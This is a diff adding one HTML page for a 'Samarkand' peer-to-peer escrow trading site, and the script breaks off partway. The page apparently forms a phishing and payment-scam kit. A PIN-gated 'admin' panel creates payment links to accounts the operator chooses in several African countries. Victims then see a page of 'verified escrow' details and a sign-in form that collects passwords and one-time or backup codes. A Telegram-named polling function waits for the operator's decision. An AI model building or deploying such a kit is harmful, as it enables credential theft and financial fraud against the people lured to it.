@@ -1,0 +1,1192 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Samarkand — P2P Escrow Trading</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link
+    href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:wght@500;600;700&family=Inter:wght@400;500;600&display=swap"
+    rel="stylesheet"
+  />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+
+  <style>
+    :root {
+      --bg-page: #0B121D;
+      --bg-gradient: radial-gradient(circle at 50% 0%, #152236 0%, #0B121D 58%, #070C14 100%);
+      --bg-card: #121A26;
+      --bg-card-elevated: #172130;
+      --bg-input: #0E1520;
+      --bg-pill: #182334;
+      --border-subtle: rgba(255, 255, 255, 0.08);
+      --border-input: rgba(255, 255, 255, 0.11);
+      --border-hover: rgba(201, 163, 128, 0.45);
+      --text-primary: #F8F6EB;
+      --text-secondary: #98A5B8;
+      --text-muted: #6E7B8F;
+      --accent-gold: #C9A380;
+      --accent-gold-light: #E0C19E;
+      --btn-text: #0B121D;
+      --art-stroke: rgba(201, 163, 128, 0.13);
+      --art-stroke-soft: rgba(142, 155, 174, 0.09);
+      --card-shadow: 0 28px 60px -18px rgba(0, 0, 0, 0.65), 0 0 0 1px rgba(255, 255, 255, 0.04);
+      --footer-bg: rgba(11, 18, 29, 0.72);
+    }
+
+    html[data-theme="light"] {
+      --bg-page: #F8F6EB;
+      --bg-gradient: radial-gradient(circle at 50% 0%, #FFFFFF 0%, #F8F6EB 62%, #EFEAD8 100%);
+      --bg-card: #FFFFFF;
+      --bg-card-elevated: #F5F2E8;
+      --bg-input: #FAF9F4;
+      --bg-pill: #EFECE0;
+      --border-subtle: rgba(11, 18, 29, 0.09);
+      --border-input: rgba(11, 18, 29, 0.14);
+      --border-hover: rgba(184, 141, 102, 0.55);
+      --text-primary: #0B121D;
+      --text-secondary: #4A5568;
+      --text-muted: #718096;
+      --accent-gold: #B88D66;
+      --accent-gold-light: #CFA782;
+      --btn-text: #0B121D;
+      --art-stroke: rgba(184, 141, 102, 0.22);
+      --art-stroke-soft: rgba(11, 18, 29, 0.08);
+      --card-shadow: 0 24px 50px -16px rgba(11, 18, 29, 0.12), 0 0 0 1px rgba(11, 18, 29, 0.04);
+      --footer-bg: rgba(248, 246, 235, 0.8);
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    html,
+    body {
+      margin: 0;
+      padding: 0;
+      min-height: 100%;
+      font-family: "Inter", system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      background-color: var(--bg-page);
+      background-image: var(--bg-gradient);
+      color: var(--text-primary);
+      transition: background-color 0.3s ease, color 0.3s ease;
+    }
+
+    .font-serif-brand {
+      font-family: "Cormorant Garamond", Georgia, serif;
+    }
+
+    .sam-card {
+      background-color: var(--bg-card);
+      border: 1px solid var(--border-subtle);
+      box-shadow: var(--card-shadow);
+    }
+
+    .input-field {
+      background-color: var(--bg-input);
+      border: 1px solid var(--border-input);
+      color: var(--text-primary);
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .input-field::placeholder {
+      color: var(--text-muted);
+    }
+
+    .input-field:focus {
+      outline: none;
+      border-color: var(--accent-gold);
+      box-shadow: 0 0 0 3px rgba(201, 163, 128, 0.16);
+    }
+
+    .btn-gold {
+      background: linear-gradient(135deg, #E0BF9A 0%, #C9A380 55%, #B88E66 100%);
+      color: var(--btn-text);
+      box-shadow: 0 10px 24px -8px rgba(201, 163, 128, 0.45);
+      transition: transform 0.15s ease, filter 0.2s ease;
+    }
+
+    .btn-gold:hover {
+      filter: brightness(1.05);
+      transform: translateY(-1px);
+    }
+
+    .btn-outline {
+      background-color: var(--bg-input);
+      border: 1px solid var(--border-input);
+      color: var(--text-primary);
+      transition: border-color 0.2s ease, background-color 0.2s ease, transform 0.15s ease;
+    }
+
+    .btn-outline:hover {
+      border-color: var(--border-hover);
+      background-color: var(--bg-card-elevated);
+      transform: translateY(-1px);
+    }
+
+    .lock-badge {
+      background: linear-gradient(145deg, rgba(201, 163, 128, 0.2) 0%, rgba(18, 26, 38, 0.9) 100%);
+      border: 1px solid rgba(201, 163, 128, 0.35);
+      box-shadow: 0 0 28px rgba(201, 163, 128, 0.18), inset 0 1px 1px rgba(255, 255, 255, 0.12);
+    }
+
+    html[data-theme="light"] .lock-badge {
+      background: linear-gradient(145deg, rgba(184, 141, 102, 0.18) 0%, rgba(255, 255, 255, 0.95) 100%);
+      border-color: rgba(184, 141, 102, 0.4);
+    }
+
+    .custom-checkbox {
+      appearance: none;
+      -webkit-appearance: none;
+      width: 16px;
+      height: 16px;
+      border-radius: 4px;
+      border: 1px solid var(--border-input);
+      background-color: var(--bg-input);
+      cursor: pointer;
+      display: inline-grid;
+      place-content: center;
+    }
+
+    .custom-checkbox:checked {
+      background-color: var(--accent-gold);
+      border-color: var(--accent-gold);
+    }
+
+    .custom-checkbox:checked::after {
+      content: "";
+      width: 8px;
+      height: 5px;
+      border-left: 2px solid #0B121D;
+      border-bottom: 2px solid #0B121D;
+      transform: rotate(-45deg) translate(0.5px, -0.5px);
+    }
+
+    .theme-switch {
+      width: 56px;
+      height: 30px;
+      border-radius: 9999px;
+      background-color: var(--bg-pill);
+      border: 1px solid var(--border-input);
+      position: relative;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 7px;
+    }
+
+    .theme-thumb {
+      position: absolute;
+      top: 3px;
+      left: 3px;
+      width: 22px;
+      height: 22px;
+      border-radius: 9999px;
+      background: linear-gradient(135deg, #E2C29E 0%, #C29970 100%);
+      transform: translateX(26px);
+      transition: transform 0.25s cubic-bezier(0.34, 1.56, 0.64, 1);
+    }
+
+    html[data-theme="light"] .theme-thumb {
+      transform: translateX(0);
+    }
+
+    .nav-pill-active {
+      background-color: rgba(201, 163, 128, 0.16);
+      color: var(--accent-gold);
+      border: 1px solid rgba(201, 163, 128, 0.4);
+    }
+
+    .nav-pill-idle {
+      background-color: transparent;
+      color: var(--text-secondary);
+      border: 1px solid transparent;
+    }
+
+    .nav-pill-idle:hover {
+      color: var(--text-primary);
+      background-color: var(--bg-pill);
+    }
+
+    #toast {
+      transform: translate(-50%, 24px);
+      opacity: 0;
+      pointer-events: none;
+      transition: transform 0.28s cubic-bezier(0.22, 1, 0.36, 1), opacity 0.28s ease;
+    }
+
+    #toast.show {
+      transform: translate(-50%, 0);
+      opacity: 1;
+      pointer-events: auto;
+    }
+
+    .bg-art-stroke {
+      stroke: var(--art-stroke);
+    }
+
+    .bg-art-stroke-soft {
+      stroke: var(--art-stroke-soft);
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col relative overflow-x-hidden">
+
+  <!-- Background Artwork -->
+  <div class="pointer-events-none fixed inset-0 overflow-hidden z-0" aria-hidden="true">
+    <svg class="absolute bottom-8 left-0 w-[48vw] min-w-[300px] max-w-[680px] h-auto opacity-90" viewBox="0 0 680 340" fill="none">
+      <path class="bg-art-stroke-soft" d="M-20 265 C 90 190, 210 215, 320 268 C 415 314, 520 285, 650 325" stroke-width="1.2" />
+      <path class="bg-art-stroke" d="M-30 295 C 85 225, 195 250, 310 298 C 405 335, 515 310, 620 345" stroke-width="1.1" />
+      <path class="bg-art-stroke-soft" d="M-10 322 C 110 260, 225 280, 355 328" stroke-width="1" />
+    </svg>
+
+    <svg class="absolute bottom-8 right-0 w-[52vw] min-w-[320px] max-w-[740px] h-auto opacity-95" viewBox="0 0 740 380" fill="none">
+      <path class="bg-art-stroke-soft" d="M110 340 C 235 280, 360 305, 490 252 C 585 214, 675 232, 760 268" stroke-width="1.2" />
+      <path class="bg-art-stroke" d="M160 365 C 295 312, 420 328, 560 282 C 635 258, 700 268, 760 295" stroke-width="1.1" />
+      <g class="bg-art-stroke" stroke-width="1.15">
+        <line x1="560" y1="88" x2="560" y2="112" />
+        <circle cx="560" cy="96" r="3" />
+        <path d="M510 185 C 504 150, 528 122, 560 112 C 592 122, 616 150, 610 185" />
+        <rect x="506" y="185" width="108" height="22" rx="1" />
+        <path d="M478 292 L 478 207 L 642 207 L 642 292" />
+        <path d="M524 292 L 524 246 C 524 226, 542 216, 560 208 C 578 216, 596 226, 596 246 L 596 292" />
+      </g>
+    </svg>
+  </div>
+
+  <!-- Header -->
+  <header id="main-header" class="relative z-20 w-full px-4 sm:px-8 py-4 sm:py-5 flex flex-wrap items-center justify-between gap-3">
+    <a href="#admin" class="flex items-center gap-2.5 sm:gap-3">
+      <svg class="w-8 h-8 sm:w-9 sm:h-9 shrink-0" viewBox="0 0 40 40" fill="none">
+        <rect x="8.5" y="8.5" width="23" height="23" rx="2" stroke="var(--accent-gold)" stroke-width="1.5" />
+        <rect x="8.5" y="8.5" width="23" height="23" rx="2" transform="rotate(45 20 20)" stroke="var(--accent-gold)" stroke-width="1.5" />
+        <circle cx="20" cy="20" r="2.2" fill="var(--accent-gold)" />
+      </svg>
+      <span class="font-serif-brand text-xl sm:text-2xl font-semibold tracking-[0.16em] uppercase" style="color: var(--text-primary);">
+        Samarkand
+      </span>
+      <span
+        class="hidden lg:inline-flex items-center px-2.5 py-1 rounded-full text-[10px] font-semibold tracking-[0.09em] uppercase"
+        style="background-color: var(--bg-pill); border: 1px solid var(--border-subtle); color: var(--text-secondary);"
+      >
+        P2P Escrow Trading
+      </span>
+    </a>
+
+    <nav id="admin-nav" class="flex items-center gap-1 p-1 rounded-xl" style="background-color: var(--bg-card); border: 1px solid var(--border-subtle);">
+      <a href="#admin" id="nav-admin" class="px-3 py-1.5 rounded-lg text-xs font-medium nav-pill-active">Admin Panel</a>
+      <a href="#login" id="nav-login" class="px-3 py-1.5 rounded-lg text-xs font-medium nav-pill-idle">Sign In</a>
+    </nav>
+
+    <div class="flex items-center gap-2.5 sm:gap-4">
+      <div class="relative" id="lang-wrapper">
+        <button
+          id="lang-btn"
+          type="button"
+          class="flex items-center gap-2 px-3 py-1.5 rounded-lg text-xs sm:text-sm font-medium"
+          style="background-color: var(--bg-pill); border: 1px solid var(--border-subtle); color: var(--text-primary);"
+        >
+          <span id="lang-label" class="hidden sm:inline">English</span>
+          <span id="lang-code" class="text-[11px] font-semibold uppercase" style="color: var(--text-secondary);">EN</span>
+        </button>
+
+        <div
+          id="lang-menu"
+          class="hidden absolute right-0 mt-2 w-40 rounded-xl py-1.5 shadow-xl z-40"
+          style="background-color: var(--bg-card); border: 1px solid var(--border-input);"
+        >
+          <button type="button" data-lang="English" data-code="EN" class="lang-option w-full px-3.5 py-2 text-left text-xs sm:text-sm flex justify-between">English<span>EN</span></button>
+          <button type="button" data-lang="Français" data-code="FR" class="lang-option w-full px-3.5 py-2 text-left text-xs sm:text-sm flex justify-between">Français<span>FR</span></button>
+          <button type="button" data-lang="Español" data-code="ES" class="lang-option w-full px-3.5 py-2 text-left text-xs sm:text-sm flex justify-between">Español<span>ES</span></button>
+          <button type="button" data-lang="العربية" data-code="AR" class="lang-option w-full px-3.5 py-2 text-left text-xs sm:text-sm flex justify-between">العربية<span>AR</span></button>
+        </div>
+      </div>
+
+      <button id="theme-toggle" type="button" class="theme-switch" aria-label="Toggle theme">
+        <span class="theme-thumb" aria-hidden="true"></span>
+      </button>
+
+      <button id="help-link" type="button" class="hidden sm:inline-block text-sm font-medium" style="color: var(--accent-gold);">
+        Need help?
+      </button>
+    </div>
+  </header>
+
+  <!-- Main -->
+  <main class="relative z-10 flex-1 flex flex-col items-center justify-center px-4 py-6 sm:py-10 w-full">
+
+    <!-- VIEW 1: ADMIN PANEL -->
+    <section id="view-admin" class="w-full max-w-4xl space-y-6">
+      <div id="admin-pin-gate" class="sam-card w-full max-w-[440px] mx-auto rounded-2xl px-6 py-8 sm:px-9 sm:py-10">
+        <div class="flex justify-center mb-5">
+          <div class="lock-badge w-14 h-14 rounded-2xl flex items-center justify-center">
+            <svg class="w-7 h-7" viewBox="0 0 24 24" fill="none" stroke="var(--accent-gold-light)" stroke-width="1.9">
+              <rect x="3" y="11" width="18" height="11" rx="2" />
+              <path d="M7 11V7a5 5 0 0 1 10 0v4" />
+            </svg>
+          </div>
+        </div>
+
+        <div class="text-center mb-6">
+          <h1 class="font-serif-brand text-3xl font-semibold mb-1">Admin Panel Login</h1>
+          <p class="text-xs sm:text-sm" style="color: var(--text-secondary);">
+            Enter your admin ID and PIN to generate payment links
+          </p>
+        </div>
+
+        <form id="admin-pin-form" class="space-y-4" novalidate>
+          <div>
+            <label for="pin-admin-id" class="block text-xs font-medium mb-1.5">Admin ID</label>
+            <input id="pin-admin-id" type="text" required placeholder="e.g., admin" class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+          </div>
+          <div>
+            <label for="pin-code-input" class="block text-xs font-medium mb-1.5">PIN</label>
+            <input id="pin-code-input" type="password" inputmode="numeric" required placeholder="Enter PIN" class="input-field w-full rounded-xl py-3 px-4 text-sm font-mono tracking-widest" />
+            <p id="pin-error" class="hidden mt-1.5 text-xs text-rose-400">Invalid Admin ID or PIN.</p>
+          </div>
+          <button type="submit" class="btn-gold w-full rounded-xl py-3 px-4 text-sm font-semibold cursor-pointer">
+            Unlock Admin Panel
+          </button>
+        </form>
+      </div>
+
+      <div id="admin-workspace" class="hidden space-y-6">
+        <div class="sam-card w-full rounded-2xl px-6 py-7 sm:px-9 sm:py-8">
+          <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-4 mb-6">
+            <div>
+              <h1 class="font-serif-brand text-2xl sm:text-3xl font-semibold">
+                Admin Escrow Panel — <span id="active-admin-label" style="color: var(--accent-gold);">admin</span>
+              </h1>
+              <p class="text-xs sm:text-sm" style="color: var(--text-secondary);">
+                Create a payment instruction and generate a client-only shortlink
+              </p>
+            </div>
+            <button id="lock-admin-btn" type="button" class="btn-outline px-3.5 py-2 rounded-xl text-xs font-medium">
+              Lock Panel
+            </button>
+          </div>
+
+          <form id="admin-form" class="grid grid-cols-1 sm:grid-cols-2 gap-4" novalidate>
+            <div>
+              <label for="admin-country" class="block text-xs font-medium mb-1.5">Country / Region (Africa)</label>
+              <select id="admin-country" class="input-field w-full rounded-xl py-3 px-4 text-sm">
+                <option value="Nigeria" data-currency="NGN" data-bank-hint="e.g., GTBank — Acc 0123456789 / NUBAN" data-mobile-hint="e.g., OPay / PalmPay — 8012345678" data-phone-hint="e.g., +234 801 234 5678" data-amount-hint="e.g., NGN 1,950,000">Nigeria (NGN)</option>
+                <option value="South Africa" data-currency="ZAR" data-bank-hint="e.g., Capitec / FNB — Acc 1628492011" data-mobile-hint="e.g., Vodacom / MTN Wallet — 082 555 0192" data-phone-hint="e.g., +27 82 555 0192" data-amount-hint="e.g., ZAR 22,800">South Africa (ZAR)</option>
+                <option value="Ghana" data-currency="GHS" data-bank-hint="e.g., Ecobank Ghana — Acc 1441009283711" data-mobile-hint="e.g., MTN MoMo — 024 412 3456" data-phone-hint="e.g., +233 24 412 3456" data-amount-hint="e.g., GHS 19,400">Ghana (GHS)</option>
+                <option value="Kenya" data-currency="KES" data-bank-hint="e.g., Equity Bank — Acc 0140294810" data-mobile-hint="e.g., M-Pesa Paybill 522522 — Acc 1284920" data-phone-hint="e.g., +254 712 345 678" data-amount-hint="e.g., KES 162,500">Kenya (KES)</option>
+                <option value="Other African Country" data-currency="USD" data-bank-hint="e.g., Local Bank / SWIFT / IBAN" data-mobile-hint="e.g., Mobile Wallet ID" data-phone-hint="e.g., +234 / +27 / +254" data-amount-hint="e.g., USD 1,250.00">Other African Country (USD / EUR)</option>
+              </select>
+            </div>
+
+            <div>
+              <label for="admin-currency" class="block text-xs font-medium mb-1.5">Currency Code</label>
+              <select id="admin-currency" class="input-field w-full rounded-xl py-3 px-4 text-sm">
+                <option value="NGN">NGN — Nigerian Naira</option>
+                <option value="ZAR">ZAR — South African Rand</option>
+                <option value="GHS">GHS — Ghanaian Cedi</option>
+                <option value="KES">KES — Kenyan Shilling</option>
+                <option value="USD">USD — US Dollar</option>
+                <option value="EUR">EUR — Euro</option>
+              </select>
+            </div>
+
+            <div class="sm:col-span-2">
+              <label class="block text-xs font-medium mb-1.5">Payment Method</label>
+              <div class="grid grid-cols-2 gap-2.5 p-1 rounded-xl" style="background-color: var(--bg-input); border: 1px solid var(--border-input);">
+                <button type="button" id="method-bank-btn" data-method="Bank Transfer" class="rounded-lg py-2.5 px-3 text-xs sm:text-sm font-medium nav-pill-active">Bank Transfer</button>
+                <button type="button" id="method-mobile-btn" data-method="Mobile Money" class="rounded-lg py-2.5 px-3 text-xs sm:text-sm font-medium nav-pill-idle">Mobile Money</button>
+              </div>
+              <input type="hidden" id="admin-method" value="Bank Transfer" />
+            </div>
+
+            <div>
+              <label for="admin-account" id="admin-account-label" class="block text-xs font-medium mb-1.5">Account to Receive Funds</label>
+              <input id="admin-account" type="text" required class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+            </div>
+
+            <div>
+              <label for="admin-phone" class="block text-xs font-medium mb-1.5">Phone Number (Optional)</label>
+              <input id="admin-phone" type="tel" class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+            </div>
+
+            <div>
+              <label for="admin-trade-id" class="block text-xs font-medium mb-1.5">Trade ID</label>
+              <input id="admin-trade-id" type="text" required placeholder="e.g., SMK-849201" class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+            </div>
+
+            <div>
+              <label for="admin-amount" class="block text-xs font-medium mb-1.5">Amount</label>
+              <input id="admin-amount" type="text" required class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+            </div>
+
+            <div class="sm:col-span-2 pt-1 flex flex-wrap items-center gap-3">
+              <button type="submit" class="btn-gold rounded-xl py-3 px-6 text-sm font-semibold cursor-pointer">Create &amp; Generate Shortlink</button>
+              <button type="button" id="fill-sample-btn" class="btn-outline rounded-xl py-3 px-4 text-xs font-medium">Fill Sample Data</button>
+            </div>
+          </form>
+
+          <div id="latest-link-box" class="hidden mt-5 p-4 rounded-xl flex flex-col sm:flex-row sm:items-center justify-between gap-3" style="background-color: var(--bg-input); border: 1px solid var(--border-hover);">
+            <div class="min-w-0">
+              <div class="text-[11px] uppercase tracking-wider font-semibold mb-1" style="color: var(--accent-gold);">Generated Client Shortlink</div>
+              <div id="latest-link-text" class="text-xs font-mono truncate"></div>
+            </div>
+            <div class="flex items-center gap-2 shrink-0">
+              <button type="button" id="latest-copy-btn" class="btn-outline px-3 py-1.5 rounded-lg text-xs font-medium">Copy</button>
+              <a id="latest-open-btn" href="#pay" class="btn-gold px-3 py-1.5 rounded-lg text-xs font-semibold">Open Client View</a>
+            </div>
+          </div>
+        </div>
+
+        <div class="sam-card w-full rounded-2xl px-6 py-6 sm:px-8 sm:py-7">
+          <div class="flex items-center justify-between gap-3 mb-4">
+            <h2 class="font-serif-brand text-xl sm:text-2xl font-semibold">Generated Client Links</h2>
+            <span id="trade-count" class="text-xs px-2.5 py-1 rounded-full font-medium" style="background-color: var(--bg-pill); color: var(--text-secondary);">0 trades</span>
+          </div>
+
+          <div class="overflow-x-auto">
+            <table class="w-full text-left border-collapse min-w-[720px]">
+              <thead>
+                <tr style="border-bottom: 1px solid var(--border-subtle); color: var(--text-muted);" class="text-[11px] uppercase tracking-wider">
+                  <th class="py-3 pr-3 font-semibold">Trade ID</th>
+                  <th class="py-3 px-3 font-semibold">Country</th>
+                  <th class="py-3 px-3 font-semibold">Method</th>
+                  <th class="py-3 px-3 font-semibold">Account</th>
+                  <th class="py-3 px-3 font-semibold">Phone</th>
+                  <th class="py-3 px-3 font-semibold">Amount</th>
+                  <th class="py-3 pl-3 font-semibold text-right">Actions</th>
+                </tr>
+              </thead>
+              <tbody id="trades-tbody" class="text-xs sm:text-sm"></tbody>
+            </table>
+            <p id="empty-table-msg" class="text-center py-8 text-xs sm:text-sm" style="color: var(--text-muted);">
+              No trades yet. Fill the form above to generate a client payment shortlink.
+            </p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- VIEW 2: CLIENT PAYMENT (#pay?...) -->
+    <section id="view-pay" class="hidden w-full max-w-[460px]">
+      <div class="sam-card w-full rounded-2xl px-6 py-8 sm:px-9 sm:py-10">
+        <div class="text-center mb-6">
+          <span class="inline-block px-2.5 py-0.5 rounded-full text-[10px] font-semibold uppercase tracking-widest mb-2" style="background-color: var(--bg-pill); border: 1px solid var(--border-hover); color: var(--accent-gold);">
+            Escrow Payment Request
+          </span>
+          <h1 class="font-serif-brand text-[32px] font-semibold mb-1">Transaction Details</h1>
+          <p class="text-[13px]" style="color: var(--text-secondary);">Review the verified escrow details before proceeding</p>
+        </div>
+
+        <div class="rounded-xl p-4 sm:p-5 space-y-3.5 mb-7" style="background-color: var(--bg-input); border: 1px solid var(--border-input);">
+          <div class="flex items-center justify-between gap-2 pb-3" style="border-bottom: 1px solid var(--border-subtle);">
+            <span class="text-xs uppercase tracking-wider" style="color: var(--text-muted);">Trade ID</span>
+            <span id="pay-trade-id" class="text-sm font-semibold font-mono" style="color: var(--accent-gold);">—</span>
+          </div>
+          <div class="flex items-center justify-between gap-2 pb-3" style="border-bottom: 1px solid var(--border-subtle);">
+            <span class="text-xs uppercase tracking-wider" style="color: var(--text-muted);">Country / Currency</span>
+            <span id="pay-country-currency" class="text-sm font-medium">—</span>
+          </div>
+          <div class="flex items-center justify-between gap-2 pb-3" style="border-bottom: 1px solid var(--border-subtle);">
+            <span class="text-xs uppercase tracking-wider" style="color: var(--text-muted);">Payment Method</span>
+            <span id="pay-method" class="text-xs font-semibold px-2.5 py-0.5 rounded-full" style="background-color: rgba(201, 163, 128, 0.14); color: var(--accent-gold-light);">—</span>
+          </div>
+          <div class="flex items-start justify-between gap-3 pb-3" style="border-bottom: 1px solid var(--border-subtle);">
+            <span class="text-xs uppercase tracking-wider shrink-0" style="color: var(--text-muted);">Account</span>
+            <span id="pay-account" class="text-sm font-medium text-right">—</span>
+          </div>
+          <div id="pay-phone-row" class="flex items-center justify-between gap-2 pb-3" style="border-bottom: 1px solid var(--border-subtle);">
+            <span class="text-xs uppercase tracking-wider shrink-0" style="color: var(--text-muted);">Phone Number</span>
+            <span id="pay-phone" class="text-sm font-mono">—</span>
+          </div>
+          <div class="flex items-center justify-between gap-2 pt-0.5">
+            <span class="text-xs uppercase tracking-wider" style="color: var(--text-muted);">Amount</span>
+            <span id="pay-amount" class="font-serif-brand text-2xl font-semibold" style="color: var(--accent-gold-light);">—</span>
+          </div>
+        </div>
+
+        <div class="space-y-3">
+          <button id="approve-transaction-btn" type="button" class="btn-gold w-full rounded-xl py-3.5 px-4 text-sm font-semibold cursor-pointer">Approve Transaction</button>
+          <button id="cancel-payment-btn" type="button" class="btn-outline w-full rounded-xl py-3.5 px-4 text-sm font-medium cursor-pointer">Cancel Payment</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- VIEW 3: LOGIN + AUTHENTICATION (#login) -->
+    <section id="view-login" class="hidden w-full max-w-[440px]">
+      <div class="sam-card w-full rounded-2xl px-6 py-8 sm:px-9 sm:py-10">
+        <div id="login-context-banner" class="hidden mb-5 px-3.5 py-2.5 rounded-xl text-xs font-medium text-center" style="background-color: rgba(201, 163, 128, 0.14); border: 1px solid rgba(201, 163, 128, 0.35); color: var(--accent-gold-light);"></div>
+
+        <div id="client-creds-step">
+          <div class="text-center mb-7">
+            <h1 class="font-serif-brand text-[34px] font-semibold mb-1.5">Sign in to Samarkand</h1>
+            <p class="text-[13px] sm:text-sm" style="color: var(--text-secondary);">Peer-to-peer crypto trading with cryptographic escrow</p>
+          </div>
+
+          <form id="login-form" class="space-y-4" novalidate>
+            <div>
+              <label for="email-input" class="block text-xs font-medium mb-1.5">Email or Username</label>
+              <input id="email-input" type="text" autocomplete="username" placeholder="Enter your email or username" class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+              <p id="email-error" class="hidden mt-1.5 text-xs text-rose-400">Please enter your email or username.</p>
+            </div>
+
+            <div>
+              <div class="flex items-center justify-between mb-1.5">
+                <label for="password-input" class="text-xs font-medium">Password</label>
+                <a href="#login" id="reset-password-link" class="text-xs font-medium" style="color: var(--accent-gold);">Reset password</a>
+              </div>
+              <input id="password-input" type="password" autocomplete="current-password" placeholder="Enter your password" class="input-field w-full rounded-xl py-3 px-4 text-sm" />
+              <p id="password-error" class="hidden mt-1.5 text-xs text-rose-400">Please enter your password.</p>
+            </div>
+
+            <label class="inline-flex items-center gap-2.5 cursor-pointer text-xs sm:text-[13px]" style="color: var(--text-secondary);">
+              <input id="remember-me" type="checkbox" class="custom-checkbox" />
+              <span>Remember me</span>
+            </label>
+
+            <button type="submit" class="btn-gold w-full rounded-xl py-3 px-4 text-sm font-semibold cursor-pointer">Login</button>
+
+            <div class="pt-2 text-center text-xs" style="color: var(--text-secondary);">
+              Don&apos;t have an account?
+              <a href="#login" id="signup-link" class="font-medium ml-1" style="color: var(--accent-gold);">Sign up</a>
+            </div>
+          </form>
+        </div>
+
+        <div id="client-auth-step" class="hidden">
+          <div class="text-center mb-6">
+            <h1 class="font-serif-brand text-[32px] font-semibold mb-1.5">Authentication</h1>
+            <p class="text-[13px] sm:text-sm" style="color: var(--text-secondary);">Enter your 6-digit code or BK-XXXX backup code</p>
+          </div>
+
+          <form id="client-auth-form" class="space-y-4" novalidate>
+            <div>
+              <label for="client-otp-input" class="block text-xs font-medium mb-1.5">Authentication Code</label>
+              <input id="client-otp-input" type="text" required placeholder="e.g., 482910 or BK-1042" class="input-field w-full rounded-xl py-3 px-4 text-sm font-mono tracking-widest" />
+              <p id="client-otp-error" class="hidden mt-1.5 text-xs text-rose-400">Enter a valid 6-digit code or BK-XXXX backup code.</p>
+            </div>
+            <button type="submit" class="btn-gold w-full rounded-xl py-3 px-4 text-sm font-semibold cursor-pointer">Verify &amp; Confirm</button>
+            <button id="back-to-creds-btn" type="button" class="btn-outline w-full rounded-xl py-2.5 px-4 text-xs font-medium cursor-pointer">Back to Login</button>
+          </form>
+        </div>
+      </div>
+    </section>
+
+    <!-- VIEW 4: OUTCOME (#status) -->
+    <section id="view-status" class="hidden w-full max-w-[440px]">
+      <div class="sam-card w-full rounded-2xl px-6 py-8 sm:px-9 sm:py-10 text-center">
+        <span id="status-pill" class="inline-block px-3 py-1 rounded-full text-[11px] font-semibold uppercase tracking-widest mb-3" style="background-color: var(--bg-pill); border: 1px solid var(--border-hover); color: var(--accent-gold);">
+          Transaction Approved
+        </span>
+        <h1 id="status-title" class="font-serif-brand text-[32px] font-semibold mb-2">Transaction Approved</h1>
+        <p id="status-subtitle" class="text-xs sm:text-sm mb-6" style="color: var(--text-secondary);"></p>
+
+        <div class="rounded-xl p-4 space-y-2.5 text-left mb-7" style="background-color: var(--bg-input); border: 1px solid var(--border-input);">
+          <div class="flex items-center justify-between text-xs">
+            <span style="color: var(--text-muted);">Trade ID</span>
+            <span id="status-trade-id" class="font-mono font-semibold" style="color: var(--accent-gold);">—</span>
+          </div>
+          <div class="flex items-center justify-between text-xs">
+            <span style="color: var(--text-muted);">Amount</span>
+            <span id="status-amount" class="font-medium">—</span>
+          </div>
+          <div class="flex items-center justify-between text-xs">
+            <span style="color: var(--text-muted);">Outcome</span>
+            <span id="status-outcome" class="font-semibold">—</span>
+          </div>
+        </div>
+
+        <a id="status-back-link" href="#pay" class="btn-outline w-full rounded-xl py-3 px-4 text-sm font-medium inline-flex items-center justify-center">
+          Back to Transaction
+        </a>
+      </div>
+    </section>
+  </main>
+
+  <footer id="main-footer" class="relative z-10 w-full py-4 px-4 text-center text-[11px] sm:text-xs" style="border-top: 1px solid var(--border-subtle); background-color: var(--footer-bg); color: var(--text-muted);">
+    Protected by Samarkand Escrow Protocol &middot; End-to-end cryptographic verification
+  </footer>
+
+  <div id="toast" role="status" class="fixed bottom-16 left-1/2 z-50 px-4 py-3 rounded-xl shadow-2xl flex items-center gap-2.5 max-w-[90vw]" style="background-color: var(--bg-card-elevated); border: 1px solid var(--border-hover);">
+    <span class="w-2 h-2 rounded-full shrink-0" style="background-color: var(--accent-gold);"></span>
+    <span id="toast-message" class="text-xs sm:text-sm font-medium"></span>
+  </div>
+
+  <script>
+    (function () {
+      const STORAGE_KEY = "samarkand_escrow_trades";
+      const THEME_KEY = "samarkand-theme";
+      const DEFAULT_ADMINS = { admin: "2020" };
+      const ESCROW_API = window.location.origin;
+
+      const html = document.documentElement;
+      const toast = document.getElementById("toast");
+      const toastMessage = document.getElementById("toast-message");
+      let toastTimer = null;
+      let pollTimer = null;
+      let pendingLoginNotice = "";
+      let pendingDecision = "approved";
+      let pendingPayQuery = "";
+      let lastOutcome = null;
+      let activeAdminId = null;
+      let currentClientEmail = "";
+
+      function showToast(msg) {
+        toastMessage.textContent = msg;
+        toast.classList.add("show");
+        clearTimeout(toastTimer);
+        toastTimer = setTimeout(() => toast.classList.remove("show"), 3500);
+      }
+
+      function setBanner(msg, isError) {
+        const banner = document.getElementById("login-context-banner");
+        banner.textContent = msg;
+        banner.classList.remove("hidden");
+        banner.style.color = isError ? "#fda4af" : "var(--accent-gold-light)";
+      }
+
+      function stopPolling() {
+        if (pollTimer) {
+          clearInterval(pollTimer);
+          pollTimer = null;
+        }
+      }
+
+      function resetFormButton(selector, label) {
+        const btn = document.querySelector(selector);
+        if (btn) {
+          btn.disabled = false;
+          btn.textContent = label;
+        }
+      }
+
+      function pollTelegramDecision(requestId, onApproved, onRejected, onTimeout) {
+        stopPolling();
+        const startedAt = Date.now();
+        const maxWaitMs = 3 * 60 * 1000;
+
+        pollTimer = setInterval(async () => {
+          try {
+            const res = await fetch(`${ESCROW_API}/api/escrow/status/${encodeURIComponent(requestId)}`);
+            if (!res.ok) return;
